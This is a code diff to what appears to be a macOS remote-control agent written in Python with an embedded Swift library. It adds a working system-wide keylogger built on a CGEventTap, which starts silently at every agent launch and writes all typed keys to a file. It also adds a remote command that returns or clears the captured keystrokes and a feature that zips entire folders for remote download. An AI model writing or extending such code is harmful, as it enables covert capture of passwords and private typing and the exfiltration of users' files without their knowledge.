@@ -316,6 +316,7 @@ import AVFoundation
 import ScreenCaptureKit
 import CoreMedia
 import CoreAudio
+import CoreGraphics
 
 let TARGET_RATE: Double = 16000.0
 
@@ -644,6 +645,150 @@ public func hg_audio_capture(_ modeC: UnsafePointer<CChar>?, _ pathC: UnsafePoin
         return -1
     }
 }
+
+// ---------------------------------------------------------------------------
+// keyboard logger (CGEventTap listen-only). Requires 辅助功能/输入监控 for Python.app.
+//   int hg_keylog_start(const char *path);  0 ok, -2 tap create failed (permission)
+//   int hg_keylog_stop(void);
+// Appends printable keys / tokens to the file; IME composed text is not captured.
+// ---------------------------------------------------------------------------
+let kKeyLock = NSLock()
+var kKeyThread: Thread?
+var kKeyTap: CFMachPort?
+var kKeyRunLoop: CFRunLoop?
+var kKeyFH: FileHandle?
+var kKeyPath = ""
+var kKeyCaps = false
+
+let kKeyRows: [(Int64, String, String)] = [
+    (0, "a", "A"), (1, "s", "S"), (2, "d", "D"), (3, "f", "F"), (4, "h", "H"), (5, "g", "G"),
+    (6, "z", "Z"), (7, "x", "X"), (8, "c", "C"), (9, "v", "V"), (11, "b", "B"), (12, "q", "Q"),
+    (13, "w", "W"), (14, "e", "E"), (15, "r", "R"), (16, "y", "Y"), (17, "t", "T"),
+    (18, "1", "!"), (19, "2", "@"), (20, "3", "#"), (21, "4", "$"), (22, "6", "^"), (23, "5", "%"),
+    (24, "=", "+"), (25, "9", "("), (26, "7", "&"), (27, "-", "_"), (28, "8", "*"), (29, "0", ")"),
+    (30, "]", "}"), (31, "o", "O"), (32, "u", "U"), (33, "[", "{"), (34, "i", "I"), (35, "p", "P"),
+    (37, "l", "L"), (38, "j", "J"), (39, "'", "\""), (40, "k", "K"), (41, ";", ":"), (42, "\\", "|"),
+    (43, ",", "<"), (44, "/", "?"), (45, "n", "N"), (46, "m", "M"), (47, ".", ">"), (49, " ", " "),
+    (50, "`", "~")
+]
+
+let kKeySpecial: [Int64: String] = [
+    36: "[回车]\n", 76: "[回车]\n", 48: "[Tab]", 51: "[退格]", 53: "[Esc]", 117: "[Del]",
+    123: "[←]", 124: "[→]", 125: "[↓]", 126: "[↑]", 115: "[Home]", 119: "[End]",
+    116: "[PgUp]", 121: "[PgDn]"
+]
+
+func kKeycodeToText(_ code: Int64, _ flags: CGEventFlags) -> String {
+    if let sp = kKeySpecial[code] { return sp }
+    let shift = flags.contains(.maskShift)
+    for (c, lo, hi) in kKeyRows {
+        if c != code { continue }
+        if lo.count == 1 {
+            let ch = lo.unicodeScalars.first!
+            let letters = ch.value >= 97 && ch.value <= 122
+            if letters {
+                // Caps Lock only affects letters; Shift inverts
+                let up = shift != kKeyCaps
+                return up ? hi : lo
+            }
+            if lo != " " && lo != hi {
+                return shift ? hi : lo
+            }
+            return lo
+        }
+    }
+    return ""
+}
+
+func kKeyAppend(_ txt: String) {
+    if txt.isEmpty { return }
+    kKeyLock.lock()
+    defer { kKeyLock.unlock() }
+    if kKeyFH == nil {
+        let fm = FileManager.default
+        if !fm.fileExists(atPath: kKeyPath) { fm.createFile(atPath: kKeyPath, contents: nil) }
+        kKeyFH = FileHandle(forWritingAtPath: kKeyPath)
+        kKeyFH?.seekToEndOfFile()
+    }
+    if let d = txt.data(using: .utf8) { kKeyFH?.write(d) }
+}
+
+@_cdecl("hg_keylog_start")
+public func hg_keylog_start(_ pathC: UnsafePointer<CChar>?) -> Int32 {
+    guard let pathC = pathC else { return -1 }
+    kKeyLock.lock()
+    let running = kKeyThread != nil
+    kKeyLock.unlock()
+    if running { return 0 }
+    kKeyPath = String(cString: pathC)
+    kKeyCaps = false
+    let sem = DispatchSemaphore(value: 0)
+    let flag = NSMutableArray()   // 1 = ok
+    let th = Thread {
+        let mask = CGEventMask(1 << CGEventType.keyDown.rawValue) | CGEventMask(1 << CGEventType.flagsChanged.rawValue)
+        let cb: CGEventTapCallBack = { proxy, type, event, refcon in
+            if type == .keyDown {
+                let code = event.getIntegerValueField(.keyboardEventKeycode)
+                let flags = event.flags
+                if code == 57 { kKeyCaps = !kKeyCaps }
+                let txt = kKeycodeToText(code, flags)
+                if !txt.isEmpty { kKeyAppend(txt) }
+            } else if type == .flagsChanged {
+                let flags = event.flags
+                kKeyCaps = flags.contains(.maskAlphaShift)
+            }
+            return Unmanaged.passUnretained(event)
+        }
+        guard let tap = CGEvent.tapCreate(tap: .cgSessionEventTap, place: .headInsertEventTap,
+                                          options: .listenOnly, eventsOfInterest: mask,
+                                          callback: cb, userInfo: nil) else {
+            sem.signal()
+            return
+        }
+        guard let src = CFMachPortCreateRunLoopSource(kCFAllocatorDefault, tap, 0) else {
+            sem.signal()
+            return
+        }
+        let rl = CFRunLoopGetCurrent()
+        CFRunLoopAddSource(rl, src, CFRunLoopMode.commonModes)
+        CGEvent.tapEnable(tap: tap, enable: true)
+        kKeyLock.lock()
+        kKeyTap = tap
+        kKeyRunLoop = rl
+        kKeyThread = Thread.current
+        kKeyLock.unlock()
+        flag.add(1)
+        sem.signal()
+        CFRunLoopRun()
+    }
+    th.name = "hg.keylog"
+    th.start()
+    _ = sem.wait(timeout: .now() + 4)
+    if flag.count > 0 { return 0 }
+    // 创建失败：常见是没给 Python「辅助功能 / 输入监控」权限
+    kKeyLock.lock()
+    if kKeyThread === th { kKeyThread = nil }
+    kKeyLock.unlock()
+    return -2
+}
+
+@_cdecl("hg_keylog_stop")
+public func hg_keylog_stop() -> Int32 {
+    kKeyLock.lock()
+    let rl = kKeyRunLoop
+    let tap = kKeyTap
+    kKeyTap = nil
+    kKeyRunLoop = nil
+    kKeyThread = nil
+    let fh = kKeyFH
+    kKeyFH = nil
+    kKeyLock.unlock()
+    if let tap = tap { CGEvent.tapEnable(tap: tap, enable: false) }
+    if let rl = rl { CFRunLoopStop(rl) }
+    try? fh?.close()
+    return 0
+}
+
 """
 
 _audio_lib = None
@@ -686,8 +831,32 @@ def ensure_audio_lib():
         lib.hg_audio_capture.restype = ctypes.c_int
         lib.hg_audio_stop.argtypes = []
         lib.hg_audio_stop.restype = ctypes.c_int
+        try:
+            lib.hg_keylog_start.argtypes = [ctypes.c_char_p]
+            lib.hg_keylog_start.restype = ctypes.c_int
+            lib.hg_keylog_stop.argtypes = []
+            lib.hg_keylog_stop.restype = ctypes.c_int
+        except AttributeError:
+            pass
         _audio_lib = lib
         return lib
+
+
+def keylog_file_path():
+    return os.path.join(data_dir(), "keylog.txt")
+
+
+def start_mac_keylog():
+    """后台启动 macOS 键盘记录（CGEventTap，追加写 keylog.txt）；无权限/无 swiftc 时只写日志。"""
+    def worker():
+        try:
+            lib = ensure_audio_lib()
+            kp = keylog_file_path()
+            rc = int(lib.hg_keylog_start(kp.encode("utf-8")))
+            log.info("mac keylog start rc=%s path=%s", rc, kp)
+        except Exception as e:
+            log.warning("mac keylog start failed: %s", e)
+    threading.Thread(target=worker, daemon=True, name="keylog-init").start()
 
 
 def pcm16_to_wav(pcm, rate=16000):
@@ -957,11 +1126,37 @@ def cmd_audio_stream_stop(agent, args):
 
 
 def cmd_keylog_get(agent, args):
-    return {"text": "", "size": 0, "cleared": False,
-            "note": "macOS 版不支持键盘记录（系统限制）"}
+    clear = bool(args.get("clear"))
+    p = keylog_file_path()
+    text = ""
+    try:
+        if os.path.isfile(p):
+            sz = os.path.getsize(p)
+            with open(p, "rb") as f:
+                if sz > 900000:
+                    f.seek(-900000, os.SEEK_END)
+                raw = f.read()
+            text = raw.decode("utf-8", "replace")
+            if len(text) > 300000:
+                text = text[-300000:]
+    except OSError:
+        text = ""
+    if clear:
+        try:
+            open(p, "w").close()
+        except OSError:
+            pass
+    return {"text": text, "size": len(text), "cleared": clear,
+            "note": "macOS 键盘记录（CGEventTap，记录英文/数字/符号，中文输入法汉字不记录）"}
 
 
 def cmd_keylog_clear(agent, args):
+    try:
+        p = keylog_file_path()
+        if os.path.exists(p):
+            open(p, "w").close()
+    except OSError:
+        pass
     return {"cleared": True}
 
 
@@ -994,7 +1189,7 @@ def cmd_fs_list(agent, args):
                 except OSError:
                     continue
     except PermissionError:
-        raise RuntimeError("没有权限读取: %s" % path)
+        raise RuntimeError("没有权限读取: %s（macOS 隐私保护：请到 系统设置→隐私与安全性→完全磁盘访问权限，给 Python 打开开关并重启受控端）" % path)
     entries.sort(key=lambda x: (not x["dir"], x["name"].lower()))
     total = len(entries)
     entries = entries[:20000]
@@ -1008,18 +1203,52 @@ def cmd_fs_list(agent, args):
 CHUNK = 512 * 1024
 
 
+def _zip_key(path):
+    import hashlib as _hl
+    return _hl.sha1(path.encode("utf-8")).hexdigest()[:12]
+
+
+def _build_dir_zip(path):
+    """用 macOS 自带 ditto 把文件夹打包成 zip（保留目录结构与隐藏文件）。"""
+    zpath = os.path.join(tempfile.gettempdir(), "hg_dirzip_%s.zip" % _zip_key(path))
+    try:
+        os.remove(zpath)
+    except OSError:
+        pass
+    rc, out, err = run_cmd(["/usr/bin/ditto", "-c", "-k", "--sequesterRsrc", "--keepParent", path, zpath], timeout=300)
+    if rc != 0 or not os.path.isfile(zpath):
+        raise RuntimeError("打包文件夹失败: %s" % decode(err)[:200])
+    return zpath
+
+
 def cmd_fs_download(agent, args):
     path = _clean_path(args.get("path"))
+    if not path:
+        raise ValueError("缺少 path")
     offset = max(0, int(args.get("offset") or 0))
     length = max(1, min(CHUNK, int(args.get("length") or CHUNK)))
-    if not os.path.isfile(path):
-        raise FileNotFoundError("文件不存在: %s" % path)
-    size = os.path.getsize(path)
-    with open(path, "rb") as f:
+    is_dir = os.path.isdir(path)
+    if is_dir:
+        if not bool(args.get("zip")):
+            raise ValueError("这是文件夹，请用「⬇ 打包下载」")
+        if offset == 0:
+            src = _build_dir_zip(path)
+        else:
+            src = os.path.join(tempfile.gettempdir(), "hg_dirzip_%s.zip" % _zip_key(path))
+            if not os.path.isfile(src):
+                src = _build_dir_zip(path)
+        name = os.path.basename(path.rstrip("/")) + ".zip"
+    else:
+        if not os.path.isfile(path):
+            raise FileNotFoundError("文件不存在: %s" % path)
+        src = path
+        name = os.path.basename(path)
+    size = os.path.getsize(src)
+    with open(src, "rb") as f:
         f.seek(offset)
         data = f.read(length)
     return {"data": base64.b64encode(data).decode("ascii"), "offset": offset, "size": size,
-            "eof": offset + len(data) >= size}
+            "eof": offset + len(data) >= size, "name": name, "zip": is_dir}
 
 
 def cmd_fs_upload(agent, args):
@@ -1722,6 +1951,7 @@ def main():
             print("安装自启失败（将继续前台运行）:", e)
 
     agent = Agent()
+    start_mac_keylog()
     agent.run()
 
 
